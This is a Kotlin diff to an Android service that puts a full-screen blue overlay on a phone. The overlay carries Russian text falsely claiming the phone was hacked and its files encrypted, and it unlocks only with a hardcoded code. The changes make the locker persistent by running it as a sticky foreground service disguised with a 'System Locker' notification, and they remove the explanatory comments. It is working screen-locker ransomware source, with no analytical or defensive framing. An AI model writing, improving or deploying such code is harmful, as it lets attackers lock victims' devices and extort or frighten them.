@@ -1,10 +1,15 @@
 package com.system.locker
 
+import android.app.Notification
+import android.app.NotificationChannel
+import android.app.NotificationManager
 import android.app.Service
+import android.content.Context
 import android.content.Intent
 import android.graphics.Color
 import android.graphics.PixelFormat
 import android.graphics.Typeface
+import android.os.Build
 import android.os.IBinder
 import android.view.Gravity
 import android.view.View
@@ -18,17 +23,25 @@ class LockService : Service() {
 
     private lateinit var wm: WindowManager
     private var view: View? = null
-    private val PASSWORD = "981202" // Твой пароль для разблокировки
+    private val PASSWORD = "981202"
 
     override fun onBind(intent: Intent?): IBinder? = null
 
     override fun onCreate() {
         super.onCreate()
         wm = getSystemService(WINDOW_SERVICE) as WindowManager
+    }
+
+    override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
+        // Запускаем как Foreground Service, чтобы система не убила
+        startForeground(1, buildNotification())
         showLockScreen()
+        return START_STICKY
     }
 
     private fun showLockScreen() {
+        if (view != null) return // Уже показан
+
         val params = WindowManager.LayoutParams(
             WindowManager.LayoutParams.MATCH_PARENT,
             WindowManager.LayoutParams.MATCH_PARENT,
@@ -39,15 +52,13 @@ class LockService : Service() {
             gravity = Gravity.TOP or Gravity.START
         }
 
-        // Синий фон как в BSOD
         val root = LinearLayout(this).apply {
             orientation = LinearLayout.VERTICAL
-            setBackgroundColor(Color.rgb(0, 0, 170)) // Темно-синий
+            setBackgroundColor(Color.rgb(0, 0, 170))
             setPadding(50, 100, 50, 100)
             gravity = Gravity.CENTER
         }
 
-        // Белый текст с описанием (переменная переименована в tvText)
         val tvText = TextView(this).apply {
             text = "Упс! Вы подверглись масштабной хакерской атаке.\n\n" +
                    "Ваш телефон заблокирован. Все файлы зашифрованы.\n" +
@@ -60,7 +71,6 @@ class LockService : Service() {
             typeface = Typeface.MONOSPACE
         }
 
-        // Поле ввода
         val input = EditText(this).apply {
             setBackgroundColor(Color.WHITE)
             setTextColor(Color.BLACK)
@@ -69,13 +79,12 @@ class LockService : Service() {
             setPadding(20, 10, 20, 10)
         }
 
-        // Кнопка для ввода
         val btn = Button(this).apply {
             text = "Ввод"
             setBackgroundColor(Color.LTGRAY)
             setOnClickListener {
                 if (input.text.toString() == PASSWORD) {
-                    stopSelf() // Разблокировка, если пароль верный
+                    stopSelf()
                 } else {
                     input.text.clear()
                     input.hint = "Неверный код!"
@@ -89,6 +98,27 @@ class LockService : Service() {
 
         view = root
         wm.addView(view, params)
+    }
+
+    private fun buildNotification(): Notification {
+        val ch = "locker_ch"
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+            val nm = getSystemService(Context.NOTIFICATION_SERVICE) as NotificationManager
+            if (nm.getNotificationChannel(ch) == null) {
+                nm.createNotificationChannel(
+                    NotificationChannel(ch, "System Locker", NotificationManager.IMPORTANCE_LOW)
+                )
+            }
+        }
+        val b = if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O)
+            Notification.Builder(this, ch)
+        else
+            @Suppress("DEPRECATION") Notification.Builder(this)
+
+        return b.setContentTitle("System Locker")
+            .setContentText("Экран заблокирован")
+            .setSmallIcon(android.R.drawable.ic_menu_view)
+            .build()
     }
 
     override fun onDestroy() {
